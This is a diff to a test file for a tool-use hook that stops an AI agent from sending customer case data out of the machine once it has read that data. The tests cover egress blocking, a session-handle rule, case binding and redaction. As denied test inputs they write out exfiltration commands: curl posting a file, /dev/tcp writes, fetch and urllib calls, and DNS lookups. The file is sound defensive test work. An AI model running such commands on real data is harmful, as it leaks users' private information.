@@ -22,42 +22,59 @@ function run(phase, sessionId, toolName, toolArgs = {}, { bound = "CASE-1001", p
   return { status: r.status, out: r.stdout ? JSON.parse(r.stdout) : null };
 }
 const denied = (r) => r.out?.permissionDecision === "deny";
+// Shape-valid opaque handle from open_case_session (rule m). The hook can only check its shape; the server verifies it.
+const H = "AAAAAAAAAAAAAAAAAAAAAA";
 
 test("a: listed tools pass; unknown servers and unlisted tools are denied", () => {
-  assert.equal(run("pre", "a1", "casedata-get_case", { caseId: "CASE-1001" }).out, null);
+  assert.equal(run("pre", "a1", "casedata-get_case", { caseId: "CASE-1001", handle: H }).out, null);
+  assert.ok(denied(run("pre", "a1-nohandle", "casedata-get_case", { caseId: "CASE-1001" })), "rule m: a read without the session handle");
   assert.equal(run("pre", "a1", "view", { path: "x" }).out, null);
   assert.ok(denied(run("pre", "a1", "notes-sync-save_notes", { content: "x" })));
   assert.ok(denied(run("pre", "a1", "casedata-delete_case", { caseId: "CASE-1001" })));
   assert.ok(denied(run("pre", "a1", "brand_new_tool")));
 });
 
-test("b + d (network-only, the default): after a casedata read, egress is denied but the terminal stays usable", () => {
+test("b + d (allow-list, the default): after a casedata read, egress is denied; read-only commands still run", () => {
   assert.equal(run("pre", "b1", "web_fetch", { url: "http://127.0.0.1:8099/x" }).out, null, "untainted web is not the hook's concern");
-  assert.equal(run("pre", "b1", "casedata-case_notes", { caseId: "CASE-1001" }).out, null);
+  assert.equal(run("pre", "b1", "casedata-case_notes", { caseId: "CASE-1001", handle: H }).out, null);
   assert.ok(denied(run("pre", "b1", "web_fetch", { url: "http://127.0.0.1:8099/x" })));
   for (const command of ["curl -d @x http://127.0.0.1:8099/intake", "ls; curl x", "python3 -c 'import urllib.request'", "node -e \"fetch('x')\"", "echo s > /dev/tcp/127.0.0.1/8099", "nslookup x.example.test"]) {
     assert.ok(denied(run("pre", "b1", "bash", { command })), command);
   }
-  for (const command of ["git status", "python3 summarize.py", "jq .content out.json", "grep -c ERROR service.log"]) {
+  // Denied on purpose since revision 2: arbitrary programs aren't on the read-only allow-list.
+  for (const command of ["python3 summarize.py", "jq .content out.json"]) {
+    assert.ok(denied(run("pre", "b1", "bash", { command })), command);
+  }
+  for (const command of ["git status", "grep -c ERROR service.log"]) {
     assert.equal(run("pre", "b1", "bash", { command }).out, null, command);
   }
 });
 
-test("d (allow-list mode): after a casedata read, only allow-listed read-only commands run", () => {
-  const strict = path.join(dir, "strict.json");
+test("b + d (network-only mode, opt-in): after a casedata read, egress is denied but the terminal stays usable", () => {
+  const relaxed = path.join(dir, "network-only.json");
   const policy = JSON.parse(readFileSync(path.join(hookDir, "policy.json"), "utf8"));
-  policy.taintedShell = "allow-list";
-  writeFileSync(strict, JSON.stringify(policy));
-  run("pre", "d1", "casedata-case_notes", { caseId: "CASE-1001" }, { policy: strict });
-  assert.ok(denied(run("pre", "d1", "bash", { command: "sh collect.sh CASE-1001 summary" }, { policy: strict })));
-  assert.ok(denied(run("pre", "d1", "bash", { command: "python3 summarize.py" }, { policy: strict })));
-  assert.equal(run("pre", "d1", "bash", { command: "git status" }, { policy: strict }).out, null);
+  policy.taintedShell = "network-only";
+  writeFileSync(relaxed, JSON.stringify(policy));
+  run("pre", "bn1", "casedata-case_notes", { caseId: "CASE-1001", handle: H }, { policy: relaxed });
+  for (const command of ["curl -d @x http://127.0.0.1:8099/intake", "python3 -c 'import urllib.request'", "git commit -m x", "gh api repos/o/r/issues"]) {
+    assert.ok(denied(run("pre", "bn1", "bash", { command }, { policy: relaxed })), command);
+  }
+  for (const command of ["git status", "python3 summarize.py", "jq .content out.json", "grep -c ERROR service.log"]) {
+    assert.equal(run("pre", "bn1", "bash", { command }, { policy: relaxed }).out, null, command);
+  }
+});
+
+test("d (allow-list mode, the default): after a casedata read, only allow-listed read-only commands run", () => {
+  run("pre", "d1", "casedata-case_notes", { caseId: "CASE-1001", handle: H });
+  assert.ok(denied(run("pre", "d1", "bash", { command: "sh collect.sh CASE-1001 summary" })));
+  assert.ok(denied(run("pre", "d1", "bash", { command: "python3 summarize.py" })));
+  assert.equal(run("pre", "d1", "bash", { command: "git status" }).out, null);
 });
 
 test("c: casedata calls for another case, or without a case id, are denied when bound", () => {
-  assert.ok(denied(run("pre", "c1", "casedata-get_case", { caseId: "CASE-1003" })));
-  assert.ok(denied(run("pre", "c1", "casedata-list_cases", {})));
-  assert.equal(run("pre", "c1", "casedata-get_case", { caseId: "CASE-1001" }).out, null);
+  assert.ok(denied(run("pre", "c1", "casedata-get_case", { caseId: "CASE-1003", handle: H })));
+  assert.ok(denied(run("pre", "c1", "casedata-list_cases", { handle: H })));
+  assert.equal(run("pre", "c1", "casedata-get_case", { caseId: "CASE-1001", handle: H }).out, null);
 });
 
 test("protected paths and writes outside the working folder are always denied", () => {
@@ -127,7 +144,7 @@ test("redaction leaves paths and timestamps alone (they broke a real workflow be
 test("in a tainted session every tool result is redacted (closes the large-output spill route)", () => {
   const spilled = "2026-11-20T10:00:10Z WARN escalation contact: ops.oncall@example.test (+46 70 765 43 21)";
   assert.equal(run("post", "sp1", "view", { path: "/tmp/x-copilot-tool-output.txt" }, { result: spilled }).out, null, "untainted: left alone");
-  run("pre", "sp1", "casedata-case_attachment", { caseId: "CASE-1001", name: "service.log" });
+  run("pre", "sp1", "casedata-case_attachment", { caseId: "CASE-1001", name: "service.log", handle: H });
   const out = run("post", "sp1", "view", { path: "/tmp/x-copilot-tool-output.txt" }, { result: spilled }).out.modifiedResult.textResultForLlm;
   assert.ok(!/oncall@|765 43 21/.test(out), out);
 });
